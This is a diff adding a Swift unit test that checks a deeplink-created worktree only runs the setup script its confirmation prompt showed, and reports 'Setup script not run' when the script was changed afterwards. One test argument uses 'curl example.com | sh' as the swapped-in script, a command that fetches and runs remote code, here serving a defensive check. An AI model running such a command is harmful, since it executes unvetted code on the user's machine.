@@ -2091,6 +2091,38 @@ struct AppFeatureDeeplinkTests {
     await store.skipInFlightEffects(strict: false)
   }
 
+  /// The creation can take minutes, for example to fetch.
+  @Test(.dependencies, arguments: ["npm ci", ""], ["npm ci", "curl example.com | sh"])
+  func onlyTheSetupScriptALinkShowedRuns(shown: String, current: String) async {
+    let worktree = makeWorktree()
+    @Shared(.repositorySettings(worktree.repositoryRootURL)) var settings
+    $settings.withLock { $0.setupScript = shown }
+    let (firstTabs, continuation) = AsyncStream.makeStream(of: Bool.self)
+    let store = makeStore(worktree: worktree)
+    store.dependencies.uuid = .incrementing
+    store.dependencies.gitClient.localBranchNames = { _ in try await Task.never() }
+    store.dependencies.terminalClient.send = { command in
+      if case .ensureInitialTab(_, let runsSetupScript, _) = command { continuation.yield(runsSetupScript) }
+    }
+    await store.send(.deeplink(newWorktreeLink(branch: "feature-x")))
+    await confirmLinkQuestion(store)
+    await store.receive(\.repositories.createWorktreeInRepository)
+    let pending = store.state.repositories.pendingWorktrees.first
+    #expect(pending?.linkQuestion?.command == (shown.isEmpty ? nil : shown))
+
+    $settings.withLock { $0.setupScript = current }
+    let created = makeWorktree(id: "/tmp/repo/feature-x", name: "feature-x")
+    await store.send(
+      .repositories(
+        .createRandomWorktreeSucceeded(created, repositoryID: "/tmp/repo", pendingID: pending?.id ?? "")))
+    await store.receive(\.repositories.delegate.worktreeCreated)
+    var tabs = firstTabs.makeAsyncIterator()
+    let runsSetupScript = await tabs.next()
+    #expect(runsSetupScript == (shown == current))
+    #expect(store.state.repositories.messages.contains { $0.title == "Setup script not run" } == (shown != current))
+    await store.skipInFlightEffects(strict: false)
+  }
+
   @Test(.dependencies) func worktreeNewLinkWithoutBranchIsAskedByTheSheet() async {
     let worktree = makeWorktree()
     @Shared(.repositorySettings(worktree.repositoryRootURL)) var settings
